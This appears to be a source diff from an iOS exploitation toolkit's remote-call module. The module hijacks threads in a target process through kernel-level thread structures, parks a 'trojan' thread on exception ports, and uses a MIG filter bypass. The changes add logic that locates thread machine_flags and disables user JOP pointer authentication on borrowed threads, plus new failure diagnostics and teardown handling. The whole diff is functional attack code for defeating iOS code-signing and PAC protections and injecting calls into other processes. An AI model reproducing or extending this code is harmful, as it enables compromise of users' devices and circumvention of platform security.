@@ -1160,6 +1160,20 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         return true;
     }
 
+    for (int i = 0; i < nCands; i++) {
+        const RcFlagsCand *c = &cands[i];
+        if (c->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT && c->nearJop &&
+            c->zeroMask >= 3 && c->zeroMask * 2 >= nSampled) {
+            off_thread_machine_flags = c->off;
+            g_RC_disableJopMask = ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT;
+            RC_BRIDGE_DIAG("rawbit0=0x%x(sw=0x%x,z=%d/%d%s)",
+                           off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
+            RC_DIAG("iOS17 arm64 machine_flags nearJop-rawbit0 off=0x%x sw=0x%x z=%d/%d%s",
+                    off_thread_machine_flags, c->sw1, c->zeroMask, nSampled, probeDiag);
+            return true;
+        }
+    }
+
     for (int i = 0; i < nCands && i < 4 && dPos + 40 < sizeof(diagSummary); i++) {
         int m = snprintf(diagSummary + dPos, sizeof(diagSummary) - dPos,
                          "%sc%d=0x%x:%x/%x(e%d/z%d)", dPos ? " " : "",
@@ -2093,6 +2107,8 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     // restore_trojan_thread lines.
     const uint64_t tCallStart = rc_now_us();
     if (!wait_exception(g_RC_secondExceptionPort, &exc, newTimeout, false)) {
+        RC_FAIL_DIAG("stable/%s wait1 TIMEOUT (call=0x%llx bor=%d)",
+                     name ?: "?", (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
         RC_DIAG("stable/%s wait1 TIMEOUT (new thread didn't hit 0x301 park?)", name ?: "(addr-call)");
         printf("[%s:%d] Don't receive first exception on new thread\n", __FUNCTION__, __LINE__);
         g_RC_success = false;
@@ -2105,6 +2121,11 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     // process with SIGKILL / CODESIGNING "Invalid Page". A zeroed state is never
     // the parked 0x301 thread — drop the session instead of replying.
     if (!exception_state_is_sane(&exc)) {
+        RC_FAIL_DIAG("stable/%s wait1 non-live pc=0x%llx sp=0x%llx fl=0x%x",
+                     name ?: "?",
+                     (unsigned long long)native_strip(exc.threadState.__pc),
+                     (unsigned long long)native_strip(exc.threadState.__sp),
+                     (unsigned)exc.flavor);
         RC_DIAG("stable/%s wait1 REJECT non-live state (pc=0x%llx sp=0x%llx flavor=%u) — not replying",
                 name ?: "(addr-call)",
                 (unsigned long long)native_strip(exc.threadState.__pc),
@@ -2134,6 +2155,12 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     {
         const uint64_t faultPC = native_strip(exc.threadState.__pc);
         if (faultPC != FAKE_PC_TROJAN && faultPC != FAKE_LR_TROJAN) {
+            RC_FAIL_DIAG("stable/%s fault pc=0x%llx lr=0x%llx (call=0x%llx bor=%d)",
+                         name ?: "?",
+                         (unsigned long long)faultPC,
+                         (unsigned long long)native_strip(exc.threadState.__lr),
+                         (unsigned long long)g_RC_callThreadAddr,
+                         (int)g_RC_borrowedCallThread);
             RC_DIAG("stable/%s wait1 UNEXPECTED fault pc=0x%llx (expected 0x%x or 0x%x) — poisoning the crossing",
                     name ?: "(addr-call)",
                     (unsigned long long)faultPC,
@@ -2164,6 +2191,10 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     if (gIsPACSupported &&
         (!exc.threadState.__pc || exc.threadState.__pc == (uint64_t)-1 ||
          !exc.threadState.__lr || exc.threadState.__lr == (uint64_t)-1)) {
+        RC_FAIL_DIAG("stable/%s pac fail pc=0x%llx lr=0x%llx",
+                     name ?: "?",
+                     (unsigned long long)exc.threadState.__pc,
+                     (unsigned long long)exc.threadState.__lr);
         RC_DIAG("stable/%s remote_pac failed (pc=0x%llx lr=0x%llx) — poisoning crossing",
                 name ?: "(addr-call)",
                 (unsigned long long)exc.threadState.__pc,
@@ -2205,6 +2236,8 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
 
     ExceptionMessage exc2;
     if (!wait_exception(g_RC_secondExceptionPort, &exc2, newTimeout, false)) {
+        RC_FAIL_DIAG("stable/%s wait2 TIMEOUT (call=0x%llx bor=%d)",
+                     name ?: "?", (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
         RC_DIAG("stable/%s wait2 TIMEOUT", name ?: "(addr-call)");
         printf("[%s:%d] Don't receive second exception on new thread (name=%s) — resync\n",
                __FUNCTION__, __LINE__, name ?: "(addr-call)");
@@ -3587,6 +3620,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     const bool ios26StubPthread = SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"26.0");
     uint64_t callThreadPort = 0;
     bool createdSuspended = false;
+    uint64_t skippedUnresumedThreadAddr = 0;
 
     if (!ios26StubPthread) {
         // Park the synthetic thread by making FAKE_PC the *start routine*, the
@@ -3697,6 +3731,8 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             if (callThreadPort) {
                 g_RC_callThreadAddr = newThreadAddr;
                 createdSuspended = true;
+            } else {
+                skippedUnresumedThreadAddr = newThreadAddr;
             }
         } else if (pthreadAddr && pthreadAddr != kCanary) {
             callThreadPort = do_remote_call_temp(100, "pthread_mach_thread_np", pthreadAddr, 0, 0, 0, 0, 0, 0, 0);
@@ -3817,6 +3853,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 (unsigned long long)remoteCrashSigned);
         uint64_t ret = do_remote_call_temp(100, "thread_resume", callThreadPort, 0, 0, 0, 0, 0, 0, 0);
         if (ret != 0) {
+            RC_FAIL_DIAG("thread_resume synthetic ret=%llu", (unsigned long long)ret);
             RC_DIAG("thread_resume synthetic failed ret=%llu (no originalThreadOnly fallback)",
                     (unsigned long long)ret);
             fail_after_creator_park(RemoteCallInitFailureThreadResume, targetPid);
@@ -3834,6 +3871,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             if (tailWorkers >= 6) break;
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                a != skippedUnresumedThreadAddr &&
                 ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
                 [candidates addObject:n];
                 tailWorkers++;
@@ -3842,6 +3880,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         for (NSNumber *n in [allThreads reverseObjectEnumerator]) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                a != skippedUnresumedThreadAddr &&
                 ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
                 [candidates addObject:n];
             }
@@ -3852,6 +3891,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         for (NSNumber *n in g_RC_threadList) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                a != skippedUnresumedThreadAddr &&
                 ![candidates containsObject:n]) {
                 [candidates addObject:n];
             }
@@ -3874,6 +3914,11 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             uint64_t cand = candidates[ci].unsignedLongLongValue;
             if (thread_get_task(cand) != g_RC_taskAddr) continue;
 
+            if (!rc_disable_user_jop(cand)) {
+                RC_DIAG("borrowed-park[%lu] thread=0x%llx disable_user_jop failed",
+                        (unsigned long)ci, (unsigned long)cand);
+                continue;
+            }
             if (!set_exception_port_on_thread(secondExceptionPort, cand, useMigFilterBypass)) {
                 RC_DIAG("borrowed-park[%lu] thread=0x%llx set_exc_port failed",
                         (unsigned long)ci, (unsigned long long)cand);
@@ -3941,6 +3986,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
 
     RC_DIAG("Calling restore_trojan_thread...");
     if (!restore_trojan_thread(&g_RC_originalState)) {
+        RC_FAIL_DIAG("restore original after pthread failed");
         RC_DIAG("restore original after pthread bootstrap failed");
         // Extra thread is live; still tear down cleanly via destroy path later.
         // Original may be stuck — best-effort already tried.
@@ -3958,9 +4004,13 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // `g_RC_success = true` at the end, which used to hand callers a live-looking
     // but broken session (every later objc_msgSend then went nowhere).
     if (!g_RC_success || !g_RC_pid) {
+        RC_FAIL_DIAG("first stable getpid failed (ok=%d pid=%d call=0x%llx bor=%d)",
+                     (int)g_RC_success, g_RC_pid,
+                     (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
         RC_DIAG("first stable getpid failed (success=%d) — tearing down session",
                 (int)g_RC_success);
-        fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
+        remote_call_note_init_failure(RemoteCallInitFailureCallThread, targetPid);
+        destroy_remote_call();
         return -1;
     }
 
